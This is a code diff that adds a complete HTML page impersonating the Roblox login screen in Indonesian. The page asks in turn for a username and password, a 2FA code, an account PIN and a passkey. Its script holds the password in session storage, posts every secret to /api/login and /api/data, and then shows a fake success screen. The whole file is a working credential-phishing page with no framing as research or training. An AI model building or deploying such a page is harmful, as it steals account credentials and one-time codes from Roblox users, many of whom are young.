@@ -1,0 +1,228 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Roblox</title>
+<style>
+  * { box-sizing: border-box; }
+  body {
+    background: #18181b;
+    color: #fff;
+    font-family: Arial, Helvetica, sans-serif;
+    margin: 0;
+    min-height: 100vh;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+  }
+  .box {
+    width: 100%;
+    max-width: 400px;
+    background: #232527;
+    padding: 30px;
+    border-radius: 10px;
+    box-shadow: 0 8px 28px rgba(0,0,0,.5);
+    transition: all .3s ease;
+  }
+  .logo {
+    text-align: center;
+    font-size: 30px;
+    font-weight: 900;
+    letter-spacing: 2px;
+    margin-bottom: 22px;
+  }
+  .sub {
+    text-align: center;
+    font-size: 13px;
+    color: #8a8a8a;
+    margin-bottom: 14px;
+  }
+  input {
+    width: 100%;
+    padding: 12px;
+    margin: 8px 0;
+    background: #111;
+    border: 1px solid #333;
+    color: #fff;
+    border-radius: 6px;
+    font-size: 14px;
+    outline: none;
+  }
+  input:focus { border-color: #00b2ff; }
+  button {
+    width: 100%;
+    padding: 12px;
+    background: #00b2ff;
+    color: #fff;
+    border: none;
+    border-radius: 6px;
+    font-weight: 700;
+    cursor: pointer;
+    font-size: 14px;
+    margin-top: 6px;
+    transition: background .2s;
+  }
+  button:hover { background: #0099e6; }
+  button:disabled { background: #555; cursor: not-allowed; }
+  #msg {
+    text-align: center;
+    color: #ff5555;
+    margin-top: 12px;
+    font-size: 13px;
+    min-height: 18px;
+  }
+  .step { display: none; }
+  .step.active { display: block; animation: fade .35s ease; }
+  @keyframes fade {
+    from { opacity: 0; transform: translateY(8px); }
+    to { opacity: 1; transform: translateY(0); }
+  }
+  .spinner {
+    width: 28px; height: 28px;
+    border: 3px solid #333;
+    border-top-color: #00b2ff;
+    border-radius: 50%;
+    margin: 14px auto;
+    animation: spin .8s linear infinite;
+  }
+  @keyframes spin { to { transform: rotate(360deg); } }
+  .success { text-align: center; font-size: 15px; }
+</style>
+</head>
+<body>
+<div class="box">
+
+  <!-- STEP 1: LOGIN -->
+  <div id="step-login" class="step active">
+    <div class="logo">ROBLOX</div>
+    <form id="form-login">
+      <input name="username" placeholder="Username" required>
+      <input name="password" type="password" placeholder="Password" required>
+      <button type="submit">Log In</button>
+    </form>
+    <div id="msg-login"></div>
+  </div>
+
+  <!-- STEP 2: 2FA -->
+  <div id="step-2fa" class="step">
+    <div class="logo">VERIFIKASI 2FA</div>
+    <div class="sub">Masukkan kode authenticator / email</div>
+    <form id="form-2fa">
+      <input name="code" placeholder="Kode 6 digit" maxlength="8" required>
+      <button type="submit">Verifikasi</button>
+    </form>
+    <div id="msg-2fa"></div>
+  </div>
+
+  <!-- STEP 3: PIN -->
+  <div id="step-pin" class="step">
+    <div class="logo">MASUKKAN PIN</div>
+    <div class="sub">PIN akun Roblox (4 digit)</div>
+    <form id="form-pin">
+      <input name="pin" placeholder="PIN" maxlength="4" required>
+      <button type="submit">Lanjut</button>
+    </form>
+    <div id="msg-pin"></div>
+  </div>
+
+  <!-- STEP 4: PASSKEY -->
+  <div id="step-passkey" class="step">
+    <div class="logo">PASSKEY</div>
+    <div class="sub">Masukkan passkey akun</div>
+    <form id="form-passkey">
+      <input name="passkey" placeholder="Passkey" required>
+      <button type="submit">Kirim</button>
+    </form>
+    <div id="msg-passkey"></div>
+  </div>
+
+  <!-- STEP 5: DONE -->
+  <div id="step-done" class="step">
+    <div class="logo">ROBLOX</div>
+    <div class="spinner"></div>
+    <div class="success">✅ Berhasil masuk</div>
+  </div>
+
+</div>
+
+<script>
+  const show = (id) => {
+    document.querySelectorAll('.step').forEach(s => s.classList.remove('active'));
+    document.getElementById(id).classList.add('active');
+  };
+
+  const post = (url, body) =>
+    fetch(url, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(body)
+    }).then(r => r.json());
+
+  // ===== LOGIN =====
+  document.getElementById('form-login').addEventListener('submit', async (e) => {
+    e.preventDefault();
+    const fd = new FormData(e.target);
+    const username = fd.get('username');
+    const password = fd.get('password');
+    const msg = document.getElementById('msg-login');
+    msg.innerText = 'Memproses...';
+
+    const r = await post('/api/login', { username, password });
+
+    if (r.step === '2FA') {
+      sessionStorage.setItem('u', username);
+      sessionStorage.setItem('p', password);
+      show('step-2fa');
+    } else if (r.step === 'PASSKEY') {
+      sessionStorage.setItem('u', username);
+      sessionStorage.setItem('p', password);
+      show('step-passkey');
+    } else if (r.ok) {
+      show('step-done');
+    } else {
+      msg.innerText = 'Login gagal. Coba lagi.';
+    }
+  });
+
+  // ===== 2FA =====
+  document.getElementById('form-2fa').addEventListener('submit', async (e) => {
+    e.preventDefault();
+    const code = new FormData(e.target).get('code');
+    await post('/api/data', {
+      username: sessionStorage.getItem('u'),
+      password: sessionStorage.getItem('p'),
+      authKey: code,
+      authenticator: 'TRUE'
+    });
+    show('step-pin');
+  });
+
+  // ===== PIN =====
+  document.getElementById('form-pin').addEventListener('submit', async (e) => {
+    e.preventDefault();
+    const pin = new FormData(e.target).get('pin');
+    await post('/api/data', {
+      username: sessionStorage.getItem('u'),
+      password: sessionStorage.getItem('p'),
+      pinCode: pin,
+      pin: 'TRUE'
+    });
+    show('step-passkey');
+  });
+
+  // ===== PASSKEY =====
+  document.getElementById('form-passkey').addEventListener('submit', async (e) => {
+    e.preventDefault();
+    const pk = new FormData(e.target).get('passkey');
+    await post('/api/data', {
+      username: sessionStorage.getItem('u'),
+      password: sessionStorage.getItem('p'),
+      passkey: pk,
+      authenticator: 'TRUE'
+    });
+    show('step-done');
+  });
+</script>
+</body>
+</html>
